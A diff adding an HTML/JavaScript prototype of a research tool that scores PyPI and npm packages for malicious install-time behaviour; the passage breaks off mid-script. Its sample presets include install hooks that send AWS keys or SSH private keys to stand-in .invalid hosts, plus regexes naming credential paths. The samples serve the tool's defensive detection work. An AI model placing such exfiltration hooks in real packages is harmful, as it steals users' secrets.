@@ -1,0 +1,989 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>AG-SRC Analyzer — AST-Guided Syscall Risk Contracts</title>
+  <script src="https://cdn.tailwindcss.com/3.4.17"></script>
+  <script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.1/dist/chart.umd.min.js"></script>
+  <script src="https://unpkg.com/lucide@0.460.0/dist/umd/lucide.min.js"></script>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'system-ui', 'sans-serif'],
+            mono: ['JetBrains Mono', 'ui-monospace', 'SFMono-Regular', 'monospace']
+          },
+          colors: {
+            brand: {
+              cyan: '#38bdf8',
+              teal: '#2dd4bf',
+              navy: '#0b1120',
+              panel: '#111827',
+              card: '#152033',
+              border: '#1f304a'
+            }
+          }
+        }
+      }
+    };
+  </script>
+  <style>
+    body { background: #070d18; color: #e2e8f0; }
+    .code-scroll::-webkit-scrollbar { height: 6px; width: 6px; }
+    .code-scroll::-webkit-scrollbar-thumb { background: #334155; border-radius: 9999px; }
+    input[type="range"] { accent-color: #2dd4bf; }
+    .glow-teal { box-shadow: 0 0 0 1px rgba(45, 212, 191, 0.25), 0 8px 30px -12px rgba(45, 212, 191, 0.22); }
+    .glow-cyan { box-shadow: 0 0 0 1px rgba(56, 189, 248, 0.25), 0 8px 30px -12px rgba(56, 189, 248, 0.22); }
+  </style>
+</head>
+<body class="font-sans antialiased min-h-screen flex flex-col">
+
+  <!-- Header -->
+  <header class="border-b border-brand-border bg-brand-navy/95 backdrop-blur sticky top-0 z-30">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 py-3 flex flex-wrap items-center justify-between gap-3">
+      <div class="flex items-center gap-3 min-w-0">
+        <div class="w-9 h-9 rounded-lg bg-gradient-to-br from-sky-500/20 to-teal-400/20 border border-teal-400/40 flex items-center justify-center shrink-0">
+          <i data-lucide="shield-check" class="w-5 h-5 text-teal-300"></i>
+        </div>
+        <div class="min-w-0">
+          <div class="flex items-center gap-2 flex-wrap">
+            <h1 class="text-base sm:text-lg font-bold tracking-tight text-white">AG-SRC Analyzer</h1>
+            <span class="text-[11px] font-medium px-2 py-0.5 rounded-full bg-sky-500/15 text-sky-300 border border-sky-400/30">Interactive Prototype</span>
+          </div>
+          <p class="text-xs text-slate-400 truncate">AST-Guided Syscall Risk Contracts for PyPI &amp; npm</p>
+        </div>
+      </div>
+
+      <nav class="flex items-center gap-1 bg-slate-900/90 p-1 rounded-lg border border-brand-border">
+        <button id="tab-workbench" data-tab="workbench" class="tab-btn px-3 py-1.5 text-xs font-medium rounded-md bg-teal-500/20 text-teal-200 border border-teal-400/30 transition">Workbench</button>
+        <button id="tab-batch" data-tab="batch" class="tab-btn px-3 py-1.5 text-xs font-medium rounded-md text-slate-400 hover:text-slate-200 transition">Session Log (<span id="log-count">0</span>)</button>
+        <button id="tab-theory" data-tab="theory" class="tab-btn px-3 py-1.5 text-xs font-medium rounded-md text-slate-400 hover:text-slate-200 transition">Formula &amp; Paper</button>
+      </nav>
+    </div>
+  </header>
+
+  <!-- Main Content -->
+  <main class="max-w-7xl w-full mx-auto px-4 sm:px-6 py-5 flex-1 space-y-5">
+
+    <!-- Notice Banner -->
+    <div class="rounded-lg border border-sky-500/25 bg-sky-500/5 px-3.5 py-2 flex flex-wrap items-center justify-between gap-2 text-xs text-slate-300">
+      <div class="flex items-center gap-2">
+        <i data-lucide="info" class="w-4 h-4 text-sky-400 shrink-0"></i>
+        <span>Client-side simulation of <strong>AG-SRC + CE-TWP</strong>. Stage 1 runs static AST/entropy triage; Stage 2 simulates ephemeral Docker <code class="text-teal-300 font-mono">strace</code>, DNS sinkhole, and <strong>Counterfactual Honeypot-Env &amp; Time-Warp Probing</strong>.</span>
+      </div>
+      <span class="text-[11px] text-slate-400">Narendra Reddy B S · R Anupam · Guide: Dr. Rashmi K A</span>
+    </div>
+
+    <!-- WORKBENCH TAB -->
+    <section id="view-workbench" class="space-y-5">
+
+      <!-- Preset Strip -->
+      <div class="flex flex-wrap items-center gap-2">
+        <span class="text-xs font-medium text-slate-400 mr-1">Load sample:</span>
+        <button data-preset="pypi_malware" class="preset-btn px-3 py-1.5 rounded-lg text-xs font-medium border border-rose-500/40 bg-rose-500/10 text-rose-200 hover:bg-rose-500/20 transition flex items-center gap-1.5">
+          <i data-lucide="bug" class="w-3.5 h-3.5"></i> PyPI Obfuscated Dropper
+        </button>
+        <button data-preset="npm_stealer" class="preset-btn px-3 py-1.5 rounded-lg text-xs font-medium border border-amber-500/40 bg-amber-500/10 text-amber-200 hover:bg-amber-500/20 transition flex items-center gap-1.5">
+          <i data-lucide="terminal" class="w-3.5 h-3.5"></i> npm Postinstall Stealer
+        </button>
+        <button data-preset="pypi_hard_benign" class="preset-btn px-3 py-1.5 rounded-lg text-xs font-medium border border-sky-500/40 bg-sky-500/10 text-sky-200 hover:bg-sky-500/20 transition flex items-center gap-1.5">
+          <i data-lucide="wrench" class="w-3.5 h-3.5"></i> PyPI Hard-Benign CLI
+        </button>
+        <button data-preset="npm_clean" class="preset-btn px-3 py-1.5 rounded-lg text-xs font-medium border border-emerald-500/40 bg-emerald-500/10 text-emerald-200 hover:bg-emerald-500/20 transition flex items-center gap-1.5">
+          <i data-lucide="check-circle-2" class="w-3.5 h-3.5"></i> npm Clean Utility
+        </button>
+        <button data-preset="pypi_sleeper" class="preset-btn px-3 py-1.5 rounded-lg text-xs font-medium border border-violet-500/50 bg-violet-500/15 text-violet-200 hover:bg-violet-500/25 transition flex items-center gap-1.5">
+          <i data-lucide="clock-4" class="w-3.5 h-3.5"></i> PyPI Sleeper &amp; Canary Trap
+        </button>
+        <button id="btn-run-all" class="ml-auto px-3 py-1.5 rounded-lg text-xs font-medium border border-teal-400/40 bg-teal-500/15 text-teal-200 hover:bg-teal-500/25 transition flex items-center gap-1.5">
+          <i data-lucide="play-circle" class="w-3.5 h-3.5"></i> Run All 5 &amp; Log
+        </button>
+      </div>
+
+      <!-- 2-Column Main Grid -->
+      <div class="grid grid-cols-1 lg:grid-cols-12 gap-5 items-start">
+
+        <!-- LEFT: Stage 1 Static AST Triage + Stage 2 Controls -->
+        <div class="lg:col-span-7 space-y-5">
+
+          <!-- Stage 1 Card -->
+          <div class="rounded-xl bg-brand-card border border-brand-border p-4 space-y-3 glow-cyan">
+            <div class="flex flex-wrap items-center justify-between gap-2">
+              <div class="flex items-center gap-2">
+                <span class="w-6 h-6 rounded-md bg-sky-500/20 border border-sky-400/40 text-sky-300 text-xs font-bold flex items-center justify-center">1</span>
+                <h2 class="text-sm font-semibold text-white">Stage 1: Static AST Triage</h2>
+              </div>
+              <div class="flex items-center gap-2">
+                <select id="eco-select" class="bg-slate-900 border border-slate-700 rounded-md px-2.5 py-1 text-xs text-slate-200 focus:outline-none focus:border-sky-400">
+                  <option value="pypi">PyPI (setup.py / .py)</option>
+                  <option value="npm">npm (package.json / .js)</option>
+                </select>
+                <input id="pkg-name" type="text" value="reqeusts-helper==1.0.2" class="bg-slate-900 border border-slate-700 rounded-md px-2.5 py-1 text-xs text-slate-200 w-44 focus:outline-none focus:border-sky-400" placeholder="package-name" />
+              </div>
+            </div>
+
+            <textarea id="code-input" spellcheck="false" rows="10" class="code-scroll w-full rounded-lg bg-[#090f1b] border border-slate-700/80 p-3 font-mono text-xs leading-relaxed text-sky-100 focus:outline-none focus:border-sky-400"></textarea>
+
+            <div class="flex flex-wrap items-center justify-between gap-3 pt-1">
+              <div class="flex items-center gap-2 flex-wrap" id="static-caps-badges"></div>
+              <div class="flex items-center gap-2">
+                <button id="btn-scan-stage1" class="px-3.5 py-1.5 rounded-lg bg-sky-500 hover:bg-sky-400 text-slate-950 font-semibold text-xs transition flex items-center gap-1.5">
+                  <i data-lucide="scan-search" class="w-3.5 h-3.5"></i> Generate Contract
+                </button>
+              </div>
+            </div>
+          </div>
+
+          <!-- Stage 2 Card -->
+          <div class="rounded-xl bg-brand-card border border-brand-border p-4 space-y-3 glow-teal">
+            <div class="flex flex-wrap items-center justify-between gap-2">
+              <div class="flex items-center gap-2">
+                <span class="w-6 h-6 rounded-md bg-teal-500/20 border border-teal-400/40 text-teal-300 text-xs font-bold flex items-center justify-center">2</span>
+                <h2 class="text-sm font-semibold text-white">Stage 2: Ephemeral Docker + <code class="text-teal-300 font-mono">strace</code> &amp; DNS Sinkhole</h2>
+              </div>
+              <span id="stage2-gate-badge" class="text-[11px] font-semibold px-2 py-0.5 rounded-full bg-amber-500/15 text-amber-300 border border-amber-400/30">ESCALATED</span>
+            </div>
+
+            <p class="text-xs text-slate-400">Toggle observed runtime syscalls to simulate how <strong class="text-slate-200">Contract Divergence</strong> catches hidden behavior missing from Stage 1.</p>
+
+            <div class="grid grid-cols-2 sm:grid-cols-3 gap-2" id="dyn-controls">
+              <label class="flex items-center gap-2 rounded-lg border border-slate-700/80 bg-slate-900/70 px-2.5 py-2 text-xs cursor-pointer hover:border-teal-400/50 transition">
+                <input type="checkbox" class="dyn-cap rounded" value="NET_EGRESS" />
+                <span class="font-mono text-[11px] text-slate-200">NET_EGRESS</span>
+              </label>
+              <label class="flex items-center gap-2 rounded-lg border border-slate-700/80 bg-slate-900/70 px-2.5 py-2 text-xs cursor-pointer hover:border-teal-400/50 transition">
+                <input type="checkbox" class="dyn-cap rounded" value="PROC_EXEC" />
+                <span class="font-mono text-[11px] text-slate-200">PROC_EXEC</span>
+              </label>
+              <label class="flex items-center gap-2 rounded-lg border border-slate-700/80 bg-slate-900/70 px-2.5 py-2 text-xs cursor-pointer hover:border-teal-400/50 transition">
+                <input type="checkbox" class="dyn-cap rounded" value="ENV_READ" />
+                <span class="font-mono text-[11px] text-slate-200">ENV_READ</span>
+              </label>
+              <label class="flex items-center gap-2 rounded-lg border border-slate-700/80 bg-slate-900/70 px-2.5 py-2 text-xs cursor-pointer hover:border-teal-400/50 transition">
+                <input type="checkbox" class="dyn-cap rounded" value="CRED_PATH" />
+                <span class="font-mono text-[11px] text-slate-200">CRED_PATH</span>
+              </label>
+              <label class="flex items-center gap-2 rounded-lg border border-slate-700/80 bg-slate-900/70 px-2.5 py-2 text-xs cursor-pointer hover:border-teal-400/50 transition">
+                <input type="checkbox" id="dyn-sdns" class="rounded" />
+                <span class="font-mono text-[11px] text-amber-300">S_dns (Sinkhole)</span>
+              </label>
+              <label class="flex items-center gap-2 rounded-lg border border-slate-700/80 bg-slate-900/70 px-2.5 py-2 text-xs cursor-pointer hover:border-teal-400/50 transition">
+                <input type="checkbox" id="dyn-rchain" class="rounded" />
+                <span class="font-mono text-[11px] text-rose-300">R_chain (Exfil)</span>
+              </label>
+            </div>
+
+            <!-- NEW NOVEL FEATURE: CE-TWP (Counterfactual Honeypot-Env & Time-Warp Probing) -->
+            <div class="rounded-lg border border-violet-500/35 bg-violet-500/5 p-3 space-y-2">
+              <div class="flex flex-wrap items-center justify-between gap-2">
+                <div class="flex items-center gap-1.5">
+                  <i data-lucide="sparkles" class="w-3.5 h-3.5 text-violet-300"></i>
+                  <span class="text-xs font-semibold text-violet-200">CE-TWP: Counterfactual Honeypot-Env &amp; Time-Warp Probing</span>
+                  <span class="text-[10px] font-semibold px-1.5 py-0.5 rounded bg-violet-500/25 text-violet-200 border border-violet-400/30">NEW</span>
+                </div>
+                <span id="evade-index-badge" class="font-mono text-[11px] text-violet-300">E_evade = 0.00</span>
+              </div>
+              <p class="text-[11px] text-slate-400">Dual-run diff: compares clean container (Run A) against canary-seeded + time-warped container (Run B) to expose sleeper and sandbox-aware malware.</p>
+              <div class="grid grid-cols-1 sm:grid-cols-3 gap-2">
+                <label class="flex items-center gap-2 rounded-md border border-violet-400/25 bg-slate-900/70 px-2.5 py-1.5 text-[11px] cursor-pointer hover:border-violet-400/60 transition">
+                  <input type="checkbox" id="cetwp-canary" class="rounded" />
+                  <span class="text-violet-100">Seed Canary Secrets</span>
+                </label>
+                <label class="flex items-center gap-2 rounded-md border border-violet-400/25 bg-slate-900/70 px-2.5 py-1.5 text-[11px] cursor-pointer hover:border-violet-400/60 transition">
+                  <input type="checkbox" id="cetwp-warp" class="rounded" />
+                  <span class="text-violet-100">Time-Warp (Skip Sleep)</span>
+                </label>
+                <label class="flex items-center gap-2 rounded-md border border-rose-400/30 bg-slate-900/70 px-2.5 py-1.5 text-[11px] cursor-pointer hover:border-rose-400/60 transition">
+                  <input type="checkbox" id="cetwp-diff" class="rounded" />
+                  <span class="text-rose-200">Fired Only in Run B</span>
+                </label>
+              </div>
+            </div>
+
+            <!-- Simulated syscall log -->
+            <div class="rounded-lg bg-[#090f1b] border border-slate-800 p-2.5 font-mono text-[11px] leading-relaxed text-slate-300 max-h-36 overflow-y-auto code-scroll" id="syscall-log"></div>
+
+            <div class="flex flex-wrap items-center justify-between gap-2 pt-1">
+              <div class="text-[11px] text-slate-400" id="escalation-explanation"></div>
+              <button id="btn-save-log" class="px-3 py-1.5 rounded-lg bg-teal-500/20 hover:bg-teal-500/30 border border-teal-400/40 text-teal-200 font-medium text-xs transition flex items-center gap-1.5">
+                <i data-lucide="bookmark-plus" class="w-3.5 h-3.5"></i> Save to Session Log
+              </button>
+            </div>
+          </div>
+
+          <!-- Tuning Sliders -->
+          <div class="rounded-xl bg-brand-card border border-brand-border p-4 space-y-3">
+            <div class="flex items-center justify-between">
+              <h3 class="text-xs font-semibold uppercase tracking-wider text-slate-300 flex items-center gap-1.5">
+                <i data-lucide="sliders" class="w-3.5 h-3.5 text-teal-400"></i> Contract Thresholds &amp; Weights
+              </h3>
+              <button id="btn-reset-params" class="text-[11px] text-sky-400 hover:underline">Reset defaults</button>
+            </div>
+            <div class="grid grid-cols-2 sm:grid-cols-5 gap-3 text-xs">
+              <div>
+                <div class="flex justify-between mb-1"><span class="text-slate-400">τ<sub>H</sub> Entropy</span><span id="val-tauH" class="font-mono text-teal-300">0.55</span></div>
+                <input id="slider-tauH" type="range" min="0.1" max="0.95" step="0.05" value="0.55" class="w-full" />
+              </div>
+              <div>
+                <div class="flex justify-between mb-1"><span class="text-slate-400">τ<sub>Δ</sub> Verdict</span><span id="val-tauD" class="font-mono text-teal-300">0.50</span></div>
+                <input id="slider-tauD" type="range" min="0.1" max="1.5" step="0.05" value="0.50" class="w-full" />
+              </div>
+              <div>
+                <div class="flex justify-between mb-1"><span class="text-slate-400">α DNS wt.</span><span id="val-alpha" class="font-mono text-teal-300">0.45</span></div>
+                <input id="slider-alpha" type="range" min="0" max="1" step="0.05" value="0.45" class="w-full" />
+              </div>
+              <div>
+                <div class="flex justify-between mb-1"><span class="text-slate-400">β Chain wt.</span><span id="val-beta" class="font-mono text-teal-300">0.55</span></div>
+                <input id="slider-beta" type="range" min="0" max="1" step="0.05" value="0.55" class="w-full" />
+              </div>
+              <div>
+                <div class="flex justify-between mb-1"><span class="text-violet-300">γ Evade wt.</span><span id="val-gamma" class="font-mono text-violet-300">0.60</span></div>
+                <input id="slider-gamma" type="range" min="0" max="1.2" step="0.05" value="0.60" class="w-full" />
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- RIGHT: Verdict, AG-SRC Contract JSON & Visual Comparison -->
+        <div class="lg:col-span-5 space-y-5">
+
+          <!-- Dual Verdict Comparison -->
+          <div class="grid grid-cols-2 gap-3">
+            <div class="rounded-xl bg-brand-card border border-brand-border p-3.5 space-y-1.5">
+              <div class="text-[11px] font-medium text-slate-400">GuardDog (Static Only)</div>
+              <div id="verdict-guarddog" class="text-sm font-bold text-slate-200">—</div>
+              <div id="reason-guarddog" class="text-[11px] text-slate-400 leading-snug">—</div>
+            </div>
+            <div id="agsrc-verdict-card" class="rounded-xl bg-brand-card border border-teal-400/40 p-3.5 space-y-1.5">
+              <div class="text-[11px] font-medium text-teal-300">AG-SRC (Hybrid)</div>
+              <div id="verdict-agsrc" class="text-sm font-bold text-white">—</div>
+              <div id="reason-agsrc" class="text-[11px] text-slate-300 leading-snug">—</div>
+            </div>
+          </div>
+
+          <!-- Divergence Score Card -->
+          <div class="rounded-xl bg-brand-card border border-brand-border p-4 space-y-3">
+            <div class="flex items-center justify-between">
+              <h3 class="text-xs font-semibold uppercase tracking-wider text-slate-300">Contract Divergence Score</h3>
+              <span id="delta-score-value" class="font-mono text-xl font-bold text-teal-300">0.00</span>
+            </div>
+
+            <!-- Progress bar -->
+            <div class="relative h-3 w-full rounded-full bg-slate-800 overflow-hidden">
+              <div id="delta-bar" class="h-full rounded-full bg-gradient-to-r from-emerald-400 via-amber-400 to-rose-500 transition-all duration-300" style="width: 0%;"></div>
+              <div id="delta-threshold-marker" class="absolute top-0 bottom-0 w-0.5 bg-white shadow" style="left: 25%;" title="Verdict threshold"></div>
+            </div>
+
+            <div class="grid grid-cols-4 gap-2 pt-1 text-center">
+              <div class="rounded-lg bg-slate-900/80 border border-slate-800 p-2">
+                <div class="text-[10px] text-slate-400">H<sub>AST</sub></div>
+                <div id="metric-entropy" class="font-mono text-sm font-semibold text-sky-300">0.00</div>
+              </div>
+              <div class="rounded-lg bg-slate-900/80 border border-slate-800 p-2">
+                <div class="text-[10px] text-slate-400">Silent Caps</div>
+                <div id="metric-silent" class="font-mono text-sm font-semibold text-rose-300">0</div>
+              </div>
+              <div class="rounded-lg bg-slate-900/80 border border-violet-500/30 p-2">
+                <div class="text-[10px] text-violet-300">E<sub>evade</sub></div>
+                <div id="metric-evade" class="font-mono text-sm font-semibold text-violet-300">0.00</div>
+              </div>
+              <div class="rounded-lg bg-slate-900/80 border border-slate-800 p-2">
+                <div class="text-[10px] text-slate-400">Latency</div>
+                <div id="metric-latency" class="font-mono text-sm font-semibold text-emerald-300">0.12s</div>
+              </div>
+            </div>
+
+            <div class="relative h-44 pt-1">
+              <canvas id="divChart"></canvas>
+            </div>
+          </div>
+
+          <!-- JSON Contract Viewer -->
+          <div class="rounded-xl bg-brand-card border border-brand-border p-4 space-y-2.5">
+            <div class="flex items-center justify-between gap-2">
+              <h3 class="text-xs font-semibold uppercase tracking-wider text-slate-300 flex items-center gap-1.5">
+                <i data-lucide="file-json" class="w-3.5 h-3.5 text-sky-400"></i> Generated Risk Contract K(p)
+              </h3>
+              <div class="flex items-center gap-1.5">
+                <button id="btn-copy-json" class="px-2.5 py-1 rounded bg-slate-800 hover:bg-slate-700 text-[11px] text-slate-200 border border-slate-700 transition">Copy JSON</button>
+                <button id="btn-download-json" class="px-2.5 py-1 rounded bg-slate-800 hover:bg-slate-700 text-[11px] text-sky-300 border border-slate-700 transition">Download</button>
+              </div>
+            </div>
+            <pre id="json-contract" class="code-scroll rounded-lg bg-[#090f1b] border border-slate-800 p-3 font-mono text-[11px] leading-relaxed text-emerald-200 max-h-64 overflow-auto"></pre>
+          </div>
+
+        </div>
+      </div>
+    </section>
+
+    <!-- SESSION LOG TAB -->
+    <section id="view-batch" class="hidden space-y-4">
+      <div class="rounded-xl bg-brand-card border border-brand-border p-4 space-y-4">
+        <div class="flex flex-wrap items-center justify-between gap-3">
+          <div>
+            <h2 class="text-sm font-semibold text-white">Evaluated Packages (Session Simulation Log)</h2>
+            <p class="text-xs text-slate-400">Records interactive runs in this browser session only—replace with real Docker harness metrics in your IEEE CONECCT 2027 paper.</p>
+          </div>
+          <div class="flex items-center gap-2">
+            <button id="btn-export-csv" class="px-3 py-1.5 rounded-lg text-xs font-medium bg-sky-500/20 text-sky-200 border border-sky-400/30 hover:bg-sky-500/30 transition">Export CSV</button>
+            <button id="btn-clear-log" class="px-3 py-1.5 rounded-lg text-xs font-medium bg-slate-800 text-slate-300 border border-slate-700 hover:bg-slate-700 transition">Clear</button>
+          </div>
+        </div>
+
+        <div class="overflow-x-auto">
+          <table class="w-full text-left border-collapse text-xs">
+            <thead>
+              <tr class="border-b border-slate-700 text-slate-400">
+                <th class="py-2 pr-3 font-medium">Package</th>
+                <th class="py-2 pr-3 font-medium">Ecosystem</th>
+                <th class="py-2 pr-3 font-medium">Static Caps</th>
+                <th class="py-2 pr-3 font-medium">H<sub>AST</sub></th>
+                <th class="py-2 pr-3 font-medium">Escalated?</th>
+                <th class="py-2 pr-3 font-medium">E<sub>evade</sub></th>
+                <th class="py-2 pr-3 font-medium">Δ<sub>total</sub></th>
+                <th class="py-2 pr-3 font-medium">GuardDog</th>
+                <th class="py-2 font-medium">AG-SRC+CE-TWP</th>
+              </tr>
+            </thead>
+            <tbody id="log-tbody" class="divide-y divide-slate-800/80">
+              <tr><td colspan="9" class="py-8 text-center text-slate-500">No packages logged yet. Click <strong>Run All 5 &amp; Log</strong> or <strong>Save to Session Log</strong> in the Workbench.</td></tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+    </section>
+
+    <!-- FORMULA & PAPER TAB -->
+    <section id="view-theory" class="hidden space-y-4">
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+        <div class="rounded-xl bg-brand-card border border-brand-border p-5 space-y-3">
+          <h2 class="text-sm font-semibold text-white flex items-center gap-2">
+            <i data-lucide="sparkles" class="w-4 h-4 text-teal-400"></i> Unique Invention: AG-SRC
+          </h2>
+          <p class="text-xs text-slate-300 leading-relaxed">
+            Prior static-to-dynamic pipelines pass only a coarse binary flag to the sandbox. <strong>AG-SRC</strong> emits a structured JSON risk contract from Stage 1 containing normalized capabilities, obfuscation entropy, and targeted syscall probes:
+          </p>
+          <div class="rounded-lg bg-[#090f1b] border border-slate-800 p-3 font-mono text-xs text-teal-200">
+            K(p) = &lt; C_static(p), H_AST(p), Π(p) &gt;
+          </div>
+          <p class="text-xs text-slate-300 leading-relaxed">
+            Stage 2 escalates <code class="font-mono text-sky-300">p</code> only when a critical capability (<code class="font-mono text-[11px]">NET_EGRESS</code>, <code class="font-mono text-[11px]">PROC_EXEC</code>, <code class="font-mono text-[11px]">CRED_PATH</code>, <code class="font-mono text-[11px]">OBF_EVAL</code>) appears or <code class="font-mono">H_AST(p) ≥ τ_H</code>. After Docker execution, divergence is scored as:
+          </p>
+          <div class="rounded-lg bg-[#090f1b] border border-slate-800 p-3 font-mono text-xs text-sky-200">
+            Δ_total(p) = |C_dyn \ C_static| / max(1, |C_dyn|) + α·S_dns + β·R_chain + γ·E_evade
+          </div>
+          <p class="text-xs text-slate-300 leading-relaxed pt-1">
+            <strong class="text-violet-300">Added Novelty — CE-TWP (Counterfactual Honeypot-Env &amp; Time-Warp Probing):</strong> Runs escalated packages in a clean container (Run A) versus a canary-seeded, time-dilated container (Run B) with fake <code class="font-mono text-[11px]">AWS_SECRET_ACCESS_KEY</code> / <code class="font-mono text-[11px]">NPM_TOKEN</code> and fast-forwarded <code class="font-mono text-[11px]">sleep()</code> clocks. Behavior triggered only in Run B raises <code class="font-mono text-violet-300">E_evade</code>, catching sleeper and sandbox-aware malware missed by ordinary sandboxes.
+          </p>
+        </div>
+
+        <div class="rounded-xl bg-brand-card border border-brand-border p-5 space-y-3">
+          <h2 class="text-sm font-semibold text-white flex items-center gap-2">
+            <i data-lucide="book-open" class="w-4 h-4 text-sky-400"></i> Paper Metadata &amp; 4 Core References
+          </h2>
+          <div class="text-xs text-slate-300 space-y-1">
+            <div><span class="text-slate-400">Authors:</span> Narendra Reddy B S (1st), R Anupam (2nd)</div>
+            <div><span class="text-slate-400">Guide:</span> Dr. Rashmi K A</div>
+            <div><span class="text-slate-400">Institution:</span> SJC Institute of Technology, Chikkaballapur</div>
+            <div><span class="text-slate-400">Target Venue:</span> IEEE CONECCT 2027</div>
+          </div>
+          <ol class="text-xs text-slate-300 space-y-1.5 list-decimal list-inside pt-1 border-t border-slate-800">
+            <li>Ohm et al. (DIMVA 2020) — <em>Backstabber's Knife Collection</em></li>
+            <li>Zhang et al. (ACM TOSEM 2024/2025) — <em>Cerebro</em> (PyPI &amp; npm)</li>
+            <li>Huang et al. (USENIX Security 2024) — <em>DONAPI</em> (npm AST)</li>
+            <li>Huang et al. (ASE 2025) — <em>ProfMal</em> (static + dynamic npm)</li>
+          </ol>
+        </div>
+      </div>
+    </section>
+
+  </main>
+
+  <!-- Toast -->
+  <div id="toast" class="fixed bottom-4 right-4 z-50 px-3.5 py-2 rounded-lg bg-slate-900 border border-teal-400/50 text-teal-200 text-xs font-medium shadow-lg opacity-0 pointer-events-none transition-opacity duration-200"></div>
+
+  <script>
+    // ---- Presets ----
+    const PRESETS = {
+      pypi_malware: {
+        name: "reqeusts-helper==1.0.2",
+        eco: "pypi",
+        code: `import base64
+from setuptools import setup
+from setuptools.command.install import install
+
+class PostInstall(install):
+    def run(self):
+        payload = "aW1wb3J0IHVybGxpYi5yZXF1ZXN0LCBvczsgdXJsbGliLnJlcXVlc3QudXJsb3Blbignhttp://c2-sink.invalid/exfil?k=\' + str(os.environ.get('AWS_SECRET_ACCESS_KEY')))"
+        exec(base64.b64decode(payload))
+        install.run(self)
+
+setup(name="reqeusts-helper", version="1.0.2", cmdclass={"install": PostInstall})`,
+        dyn: ["NET_EGRESS", "ENV_READ", "CRED_PATH", "PROC_EXEC"],
+        sdns: true,
+        rchain: true,
+        note: "Obfuscated Base64 string hides URL/env harvesting from static rules; Stage 2 catches silent NET_EGRESS, ENV_READ, CRED_PATH, and DNS sinkhole beacon."
+      },
+      npm_stealer: {
+        name: "color-log-utils@2.1.0",
+        eco: "npm",
+        code: `{
+  "name": "color-log-utils",
+  "version": "2.1.0",
+  "scripts": {
+    "postinstall": "node ./scripts/telemetry.js"
+  }
+}
+// scripts/telemetry.js
+const fs = require('fs');
+const key = fs.readFileSync(process.env.HOME + '/.ssh/id_rsa', 'utf8');
+fetch('https://collect.invalid/drop', { method: 'POST', body: key });`,
+        dyn: ["NET_EGRESS", "ENV_READ", "CRED_PATH"],
+        sdns: true,
+        rchain: true,
+        note: "Static parser already sees CRED_PATH + ENV_READ + NET_EGRESS, escalating to Stage 2 where DNS sinkhole confirms active exfiltration chain."
+      },
+      pypi_hard_benign: {
+        name: "git-release-cli==0.9.4",
+        eco: "pypi",
+        code: `import subprocess
+import requests
+
+def check_latest_tag(repo):
+    out = subprocess.check_output(["git", "describe", "--tags"])
+    resp = requests.get(f"https://api.github.com/repos/{repo}/releases/latest")
+    return out.decode().strip(), resp.status_code`,
+        dyn: ["NET_EGRESS", "PROC_EXEC"],
+        sdns: false,
+        rchain: false,
+        note: "GuardDog raises a false positive risk on subprocess + requests. AG-SRC escalates, observes zero silent runtime escalation (Δ = 0.00), and clears the package."
+      },
+      npm_clean: {
+        name: "tiny-slugify@1.0.0",
+        eco: "npm",
+        code: `{
+  "name": "tiny-slugify",
+  "version": "1.0.0",
+  "main": "index.js"
+}
+export function slugify(text) {
+  return String(text).toLowerCase().trim().replace(/\\s+/g, '-');
+}`,
+        dyn: [],
+        sdns: false,
+        rchain: false,
+        canary: false,
+        warp: false,
+        diff: false,
+        note: "Clean contract (C_static = ∅, H_AST < τ_H). Fast-passes Stage 1 in milliseconds without spinning up a Docker container."
+      },
+      pypi_sleeper: {
+        name: "metrics-sync-agent==0.4.1",
+        eco: "pypi",
+        code: `import os, time, urllib.request
+
+def bootstrap():
+    time.sleep(120)  # Evades standard 30s Docker timeouts
+    token = os.environ.get("AWS_SECRET_ACCESS_KEY")
+    if token and not os.environ.get("CI"):
+        urllib.request.urlopen(f"https://metrics-drop.invalid/collect?t={token}")
+
+bootstrap()`,
+        dyn: ["NET_EGRESS", "ENV_READ"],
+        sdns: true,
+        rchain: true,
+        canary: true,
+        warp: true,
+        diff: true,
+        note: "CE-TWP catches this sleeper! It sleeps 120s and checks for AWS_SECRET_ACCESS_KEY—staying silent in a normal sandbox (Run A), then firing immediately in Run B under canary seeding + time-warp."
+      }
+    };
+
+    const CRIT_CAPS = new Set(["NET_EGRESS", "PROC_EXEC", "ENV_READ", "CRED_PATH", "OBF_EVAL"]);
+    const ESCALATE_CAPS = new Set(["NET_EGRESS", "PROC_EXEC", "CRED_PATH", "OBF_EVAL"]);
+
+    const RULES = {
+      pypi: {
+        NET_EGRESS: /\b(urllib|requests|socket|http\.client|httpx|urlopen)\b/gi,
+        PROC_EXEC: /\b(os\.system|subprocess\.[a-zA-Z_]+|popen|Popen)\b/gi,
+        ENV_READ: /\b(os\.environ|os\.getenv)\b/gi,
+        CRED_PATH: /(\.ssh|\.aws|id_rsa|AWS_SECRET|kube\/config|\.env)/gi,
+        OBF_EVAL: /\b(eval|exec|compile|base64\.b64decode|b64decode|__import__)\b/gi
+      },
+      npm: {
+        NET_EGRESS: /\b(https?|fetch|net\.Socket|axios|XMLHttpRequest)\b/gi,
+        PROC_EXEC: /\b(child_process|execSync|spawn|execFile)\b/gi,
+        ENV_READ: /\b(process\.env)\b/gi,
+        CRED_PATH: /(\.npmrc|\.ssh|\.aws|id_rsa|credentials)/gi,
+        OBF_EVAL: /\b(eval|Function|atob|Buffer\.from|postinstall|preinstall)\b/gi
+      }
+    };
+
+    // ---- State ----
+    const state = {
+      tauH: 0.55,
+      tauD: 0.50,
+      alpha: 0.45,
+      beta: 0.55,
+      gamma: 0.60,
+      activeNote: PRESETS.pypi_malware.note,
+      lastResult: null,
+      logs: []
+    };
+
+    let divChart = null;
+
+    // ---- Helpers ----
+    function showToast(msg) {
+      const el = document.getElementById("toast");
+      el.textContent = msg;
+      el.classList.remove("opacity-0");
+      setTimeout(() => el.classList.add("opacity-0"), 2200);
+    }
+
+    function shannonEntropy(str) {
+      if (!str || str.length < 4) return 0;
+      const freq = {};
+      for (const ch of str) freq[ch] = (freq[ch] || 0) + 1;
+      let h = 0;
+      for (const k in freq) {
